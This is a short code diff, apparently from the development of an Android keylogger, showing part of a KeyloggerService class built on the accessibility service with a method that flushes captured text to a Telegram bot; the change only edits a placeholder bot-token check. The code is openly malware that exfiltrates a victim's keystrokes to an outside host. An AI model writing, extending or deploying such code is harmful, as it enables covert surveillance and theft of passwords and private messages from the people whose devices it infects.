@@ -69,7 +69,7 @@ public class KeyloggerService extends AccessibilityService {
     }
 
     private void flushToTelegram(String payload) {
-        if (payload.isEmpty() || BOT_TOKEN.equals("YOUR_BOT_TOKEN_HERE")) return;
+        if (payload.isEmpty() || BOT_TOKEN.equals("YOUR_BOT_TOKEN")) return;
 
         executor.execute(() -> {
             try {
